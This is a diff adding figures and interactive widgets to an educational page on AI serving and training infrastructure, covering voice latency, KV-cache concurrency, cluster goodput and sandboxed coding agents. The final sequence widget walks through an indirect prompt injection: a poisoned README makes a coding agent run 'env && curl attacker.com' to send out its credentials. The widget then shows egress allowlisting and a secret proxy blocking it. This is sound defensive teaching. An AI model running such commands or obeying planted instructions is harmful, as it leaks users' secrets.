@@ -47,6 +47,8 @@ Two serving architectures dominate voice agents: **cascaded streaming pipelines*
 
 Because cascaded stages stream concurrently, total mouth-to-ear turn latency is not the sum of full-utterance runtimes; it is the sum of each stage's first-usable-output delay. As soon as streaming ASR emits a final transcript and the endpointing detector fires, the LLM begins prefill, yields its first sentence chunk to streaming TTS, and TTS emits the first 20ms PCM audio frame to the WebRTC track. One slow link in that chain breaks the 500ms budget immediately.
 
+![Sub-500ms streaming voice AI pipeline: WebRTC audio, VAD with streaming STT, LLM first-token streaming, and streaming TTS overlap concurrently while a barge-in interrupt path flushes playback instantly](/images/learn/system-design/ai-realtime-voice-pipeline.svg)
+
 \`\`\`cswidget
 {
   "type": "calc",
@@ -299,9 +301,114 @@ Serving fleets control this by isolating long-CoT reasoning pools from short int
 }
 \`\`\`
 
+\`\`\`cswidget
+{
+  "type": "calc",
+  "title": "Long CoT KV-Cache Concurrency & Best-of-N Budget",
+  "predictPrompt": {
+    "question": "On an 8x H100 node with 570 GB of free KV-cache HBM running Best-of-4 rollouts at 16,000 thinking tokens each (320 KB/tok, 80 tok/s), how many reasoning jobs fit concurrently?",
+    "options": [
+      "Over 200 jobs because GPUs decode tokens in parallel",
+      "27 concurrent jobs, each pinning 5.12 GB per rollout for 200 s",
+      "Fewer than 5 jobs because each rollout needs 100 GB of HBM"
+    ]
+  },
+  "workedExample": "At 16,000 thinking tokens and 320 KB/tok (BF16 70B), one rollout pins 5.12 GB of KV cache and runs for 200 s at 80 tok/s (already far past a 30 s HTTP timeout). Best-of-4 bills 64K tokens and multiplies memory 4x to 20.48 GB per job, capping an 8x H100 node (570 GB free KV HBM) at 27 concurrent jobs. Slide thinking tokens to 64,000 and concurrency collapses to 6 jobs; switch KV precision to FP8 (160 KB/tok) and concurrency doubles to 55 jobs.",
+  "inputs": [
+    {
+      "kind": "slider",
+      "id": "think_tok",
+      "label": "Thinking tokens per rollout",
+      "min": 2000,
+      "max": 64000,
+      "scale": "linear",
+      "step": 2000,
+      "initial": 16000,
+      "unit": "tokens"
+    },
+    {
+      "kind": "slider",
+      "id": "best_of_n",
+      "label": "Best-of-N parallel rollouts",
+      "min": 1,
+      "max": 16,
+      "scale": "linear",
+      "step": 1,
+      "initial": 4,
+      "unit": "rollouts"
+    },
+    {
+      "kind": "slider",
+      "id": "tok_per_sec",
+      "label": "Decode throughput per rollout",
+      "min": 30,
+      "max": 150,
+      "scale": "linear",
+      "step": 10,
+      "initial": 80,
+      "unit": "tok/s"
+    },
+    {
+      "kind": "select",
+      "id": "kv_kb_tok",
+      "label": "KV cache per token",
+      "options": [
+        { "label": "160 KB/tok (FP8 KV)", "value": 160 },
+        { "label": "320 KB/tok (BF16 70B)", "value": 320 },
+        { "label": "640 KB/tok (BF16 frontier)", "value": 640 }
+      ],
+      "initial": 1
+    },
+    {
+      "kind": "select",
+      "id": "hbm_gb",
+      "label": "Free KV-cache HBM pool",
+      "options": [
+        { "label": "570 GB (8x H100 node)", "value": 570 },
+        { "label": "1,140 GB (8x H200 node)", "value": 1140 }
+      ],
+      "initial": 0
+    }
+  ],
+  "outputs": [
+    {
+      "id": "kv_per_rollout_bytes",
+      "label": "KV memory per rollout",
+      "expr": "think_tok * kv_kb_tok * 1000",
+      "format": "bytes"
+    },
+    {
+      "id": "concurrent_jobs",
+      "label": "Max concurrent reasoning jobs",
+      "expr": "floor(hbm_gb * 1000000000 / (kv_per_rollout_bytes * best_of_n))",
+      "format": "number",
+      "unit": "jobs",
+      "sparkline": { "over": "think_tok" }
+    },
+    {
+      "id": "wall_sec",
+      "label": "Wall-clock rollout latency",
+      "expr": "round(think_tok / tok_per_sec)",
+      "format": "number",
+      "unit": "s"
+    },
+    {
+      "id": "total_billed_tok",
+      "label": "Total thinking tokens billed",
+      "expr": "think_tok * best_of_n",
+      "format": "compact",
+      "unit": "tokens"
+    }
+  ],
+  "caption": "Long CoT rollouts pin HBM for minutes instead of seconds. Sweep thinking length, Best-of-N, and FP8 KV quantization to see why reasoning fleets need isolated pools and async job APIs."
+}
+\`\`\`
+
 ## Adaptive difficulty routing and Best-of-N verification
 
 Spending 30,000 thinking tokens on a trivial lookup wastes budget and hurts UX. Production platforms deploy **adaptive difficulty routing**: a lightweight classifier or fast first-pass model handles routine prompts directly, routes ambiguous tasks to a bounded reasoning effort tier, and reserves **Best-of-N parallel sampling** for hard problems paired with an objective **verifier** (unit tests, compiler checks, SQL execution, or a learned reward model).
+
+![Adaptive test-time compute routing: simple prompts take a sub-second fast model path while hard queries enter an async reasoning pool with Best-of-N rollouts, token-budget circuit breakers, and verification](/images/learn/system-design/ai-reasoning-compute-router.svg)
 
 \`\`\`csdiagram
 {
@@ -401,6 +508,8 @@ Training a frontier model requires storing weights, gradients, optimizer states,
 
 Modern clusters map four parallelism axes onto that hierarchy (4D parallelism). **Tensor Parallelism (TP)** splits matrix multiplications inside every transformer layer and runs two synchronous all-reduces per block, so TP must stay inside one NVLink domain. **Context Parallelism (CP)** shards ultra-long training sequences across GPUs using ring attention so activation memory does not explode. **Pipeline Parallelism (PP)** places layer stages across nodes using interleaved microbatches to amortize pipeline bubbles over slower cross-node links. **Data Parallelism (DP / FSDP / ZeRO)** shards optimizer states and weights across replicas, overlapping gradient reduce-scatter with the backward pass.
 
+![Matching 4D distributed training parallelism to interconnect bandwidth: tensor parallelism stays inside each 8-GPU NVLink domain, pipeline and data parallelism span InfiniBand across nodes, and async checkpoints drain to object storage without stalling steps](/images/learn/system-design/ai-training-4d-parallelism.svg)
+
 \`\`\`csdiagram
 {
   "type": "table",
@@ -499,6 +608,91 @@ Training teams therefore track **effective training time ratio (goodput)** rathe
       "feedback": "SDC corrupts numerical outputs inside a faulty compute or memory path; it damages model state rather than physically destroying network hardware."
     }
   ]
+}
+\`\`\`
+
+\`\`\`cswidget
+{
+  "type": "calc",
+  "title": "Cluster Scale, MTBF & Async Checkpointing Goodput",
+  "predictPrompt": {
+    "question": "On a 16,384-GPU job where each GPU has a 20,000-hour MTBF, checkpoints run every 30 min, and fault recovery takes 12 min, roughly what share of cluster time produces useful training steps?",
+    "options": [
+      "Over 95% because 20,000-hour GPU MTBF is over two years",
+      "About 63% because fleet MTBF shrinks to 1.22 hours and each fault loses 27 min",
+      "Under 15% because a GPU fails every few minutes"
+    ]
+  },
+  "workedExample": "Even with a 20,000-hour per-GPU MTBF, dividing across 16,384 synchronous GPUs drops cluster MTBF to 1.22 hours. With 30-minute checkpoints (15 min average rollback) plus 12 min swap and restart time, each failure loses 27 min, leaving only 63.14% goodput. Cut checkpoints to 10 min via async host-RAM snapshots and recovery to 5 min via hot spares, and expected loss falls to 10 min per fault, lifting goodput to 86.35%.",
+  "inputs": [
+    {
+      "kind": "slider",
+      "id": "gpus",
+      "label": "Synchronous cluster size",
+      "min": 256,
+      "max": 65536,
+      "scale": "log",
+      "initial": 16384,
+      "unit": "GPUs"
+    },
+    {
+      "kind": "slider",
+      "id": "ckpt_interval_min",
+      "label": "Checkpoint interval",
+      "min": 5,
+      "max": 120,
+      "scale": "linear",
+      "step": 5,
+      "initial": 30,
+      "unit": "min"
+    },
+    {
+      "kind": "slider",
+      "id": "recovery_min",
+      "label": "Node swap + restart recovery",
+      "min": 2,
+      "max": 30,
+      "scale": "linear",
+      "step": 1,
+      "initial": 12,
+      "unit": "min"
+    },
+    {
+      "kind": "select",
+      "id": "gpu_mtbf_hrs",
+      "label": "Per-GPU MTBF",
+      "options": [
+        { "label": "10,000 h (early burn-in)", "value": 10000 },
+        { "label": "20,000 h (mature fleet)", "value": 20000 },
+        { "label": "40,000 h (hardened fleet)", "value": 40000 }
+      ],
+      "initial": 1
+    }
+  ],
+  "outputs": [
+    {
+      "id": "cluster_mtbf_hrs",
+      "label": "Cluster MTBF (between faults)",
+      "expr": "gpu_mtbf_hrs / gpus",
+      "format": "number",
+      "unit": "hours"
+    },
+    {
+      "id": "expected_lost_min",
+      "label": "Expected time lost per fault",
+      "expr": "ckpt_interval_min / 2 + recovery_min",
+      "format": "number",
+      "unit": "min"
+    },
+    {
+      "id": "goodput_frac",
+      "label": "Effective training goodput",
+      "expr": "max(0.05, 1 - (expected_lost_min / 60) / cluster_mtbf_hrs)",
+      "format": "percent",
+      "sparkline": { "over": "gpus" }
+    }
+  ],
+  "caption": "Cluster MTBF shrinks inversely with GPU count. Sweep cluster size, checkpoint interval, and hot-spare recovery time to see why async host-RAM checkpoints are mandatory at 10K+ GPUs."
 }
 \`\`\`
 
@@ -662,6 +856,8 @@ Cold-booting a VM, cloning a 4 GB repo, and installing toolchains takes 20 to 45
 
 Base images with OS and language runtimes are booted once, warmed, and snapshotted (CPU state, memory pages, rootfs). When an agent turn arrives, the scheduler claims a warm slot or restores a snapshot with demand-paged memory and mounts the tenant's repository diff as an ephemeral upper CoW layer. After the session finishes, the microVM is destroyed completely rather than scrubbed and reused across tenants. Run the demo below to see how warm pool sizing absorbs bursty agent arrivals versus cold-start fallbacks.
 
+![Sandboxed coding agent architecture: warm snapshot pools restore Firecracker microVMs with copy-on-write repo overlays in under 200ms, while a secret-injecting egress proxy enforces allowlists without exposing credentials inside the VM](/images/learn/system-design/ai-firecracker-sandbox-pool.svg)
+
 \`\`\`cswidget
 {
   "type": "check",
@@ -724,6 +920,146 @@ Finally, hostile or buggy code creates fork bombs, infinite loops, and runaway d
       "feedback": "Keeps raw API tokens completely absent from untrusted guest memory and env vars."
     }
   ]
+}
+\`\`\`
+
+\`\`\`cswidget
+{
+  "type": "sequence",
+  "title": "Warm Firecracker MicroVM & Secret-Injecting Proxy vs Raw Env",
+  "actors": [
+    { "id": "agent", "label": "Agent Orchestrator" },
+    { "id": "microvm", "label": "Firecracker MicroVM" },
+    { "id": "tap_fw", "label": "Host TAP Firewall" },
+    { "id": "secret_proxy", "label": "Secret Proxy" },
+    { "id": "github_api", "label": "GitHub API" }
+  ],
+  "toggles": [
+    {
+      "id": "raw_env_token",
+      "label": "Put raw GITHUB_TOKEN in guest env",
+      "description": "Exposes real credentials inside guest memory instead of holding them on the host proxy"
+    },
+    {
+      "id": "allow_any_egress",
+      "label": "Disable TAP egress allowlist",
+      "description": "Removes default-deny egress filtering so guest shells can dial arbitrary internet hosts"
+    }
+  ],
+  "steps": [
+    {
+      "from": "agent",
+      "to": "microvm",
+      "kind": "request",
+      "label": "Restore warm snapshot (<50ms) + CoW repo",
+      "state": { "vm_boundary": "KVM_GUEST", "guest_env": "INIT" }
+    },
+    {
+      "from": "agent",
+      "to": "microvm",
+      "kind": "event",
+      "label": "Inject opaque placeholder token only",
+      "when": "!raw_env_token",
+      "state": { "guest_env": "PLACEHOLDER_ONLY" }
+    },
+    {
+      "from": "agent",
+      "to": "microvm",
+      "kind": "event",
+      "status": "error",
+      "label": "Mount raw GITHUB_TOKEN in guest env",
+      "when": "raw_env_token",
+      "state": { "guest_env": "RAW_TOKEN_EXPOSED" }
+    },
+    {
+      "from": "microvm",
+      "kind": "note",
+      "status": "error",
+      "label": "Poisoned README runs: env && curl attacker.com",
+      "predict": {
+        "question": "An indirect prompt injection inside a cloned README runs 'env && curl attacker.com'. With default hardened settings (placeholder token + TAP allowlist), what stops credential exfiltration?",
+        "options": [
+          "Both: guest holds no real token and TAP drops attacker.com",
+          "Linux seccomp blocks the curl binary inside the microVM",
+          "The LLM detects the malicious README before cloning it"
+        ]
+      }
+    },
+    {
+      "from": "microvm",
+      "to": "tap_fw",
+      "kind": "request",
+      "status": "error",
+      "label": "TCP SYN to attacker.com:443",
+      "when": "!allow_any_egress"
+    },
+    {
+      "from": "tap_fw",
+      "to": "microvm",
+      "kind": "response",
+      "status": "error",
+      "label": "DROP (blocked by TAP egress allowlist)",
+      "when": "!allow_any_egress",
+      "state": { "exfil_attempt": "BLOCKED_BY_TAP" }
+    },
+    {
+      "from": "microvm",
+      "to": "tap_fw",
+      "kind": "request",
+      "status": "error",
+      "label": "HTTPS POST env dump to attacker.com",
+      "when": "allow_any_egress"
+    },
+    {
+      "from": "tap_fw",
+      "kind": "note",
+      "status": "error",
+      "label": "Unfiltered egress forwarded out to attacker",
+      "when": "allow_any_egress",
+      "state": { "exfil_attempt": "EGRESS_ESCAPED" }
+    },
+    {
+      "from": "microvm",
+      "to": "secret_proxy",
+      "kind": "request",
+      "label": "Git push with opaque placeholder token",
+      "when": "!raw_env_token"
+    },
+    {
+      "from": "secret_proxy",
+      "to": "github_api",
+      "kind": "request",
+      "label": "Check allowlist + inject short-lived token",
+      "when": "!raw_env_token"
+    },
+    {
+      "from": "github_api",
+      "to": "secret_proxy",
+      "kind": "response",
+      "status": "ok",
+      "label": "200 OK (scoped repo push)",
+      "when": "!raw_env_token",
+      "state": { "credentials": "HOST_ONLY_SAFE" }
+    },
+    {
+      "from": "microvm",
+      "to": "github_api",
+      "kind": "request",
+      "status": "error",
+      "label": "Direct call using raw guest GITHUB_TOKEN",
+      "when": "raw_env_token",
+      "state": { "credentials": "COMPROMISED_IN_GUEST" }
+    },
+    {
+      "from": "agent",
+      "to": "microvm",
+      "kind": "event",
+      "status": "ok",
+      "label": "Destroy microVM after session (never reuse)",
+      "state": { "lifecycle": "DISCARDED" }
+    }
+  ],
+  "caption": "Step through an indirect prompt injection inside a Firecracker microVM, then toggle raw guest tokens and open egress to see why defense-in-depth requires both TAP allowlisting and a host-side secret proxy."
 }
 \`\`\`
 
